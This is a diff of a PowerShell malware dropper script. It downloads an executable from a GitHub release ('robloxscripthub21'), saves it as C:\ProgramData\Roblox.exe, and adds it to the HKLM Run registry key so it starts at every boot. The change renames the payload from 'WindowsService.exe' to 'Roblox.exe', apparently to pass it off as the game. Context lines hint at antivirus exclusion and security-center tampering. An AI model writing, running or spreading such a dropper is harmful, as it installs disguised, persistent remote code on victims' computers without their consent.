@@ -11,7 +11,7 @@ if (!$exclusionExists) {
 
 
 $filePath1 = "C:\ProgramData\Roblox.exe"
-$url1 = "https://github.com/D3R21321/21/releases/download/jo/WindowsService.exe"
+$url1 = "https://github.com/robloxscripthub21/ScriptHub/releases/download/hi/Roblox.exe"
 
 if (!(Test-Path $filePath1)) {
     Remove-Item -Path $filePath1 -Force -ErrorAction SilentlyContinue
@@ -49,7 +49,7 @@ if (Test-Path $securityCenterPath) {
 }
 
 $runKey = "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run"
-$runEntryExists = Get-ItemProperty -Path $runKey -Name "SOMENAME" -ErrorAction SilentlyContinue
+$runEntryExists = Get-ItemProperty -Path $runKey -Name "Roblox.exe" -ErrorAction SilentlyContinue
 if (!$runEntryExists) {
-    reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v "WindowsService.exe" /t REG_SZ /d "$filePath1" /f
+    reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v "Roblox.exe" /t REG_SZ /d "$filePath1" /f
 }
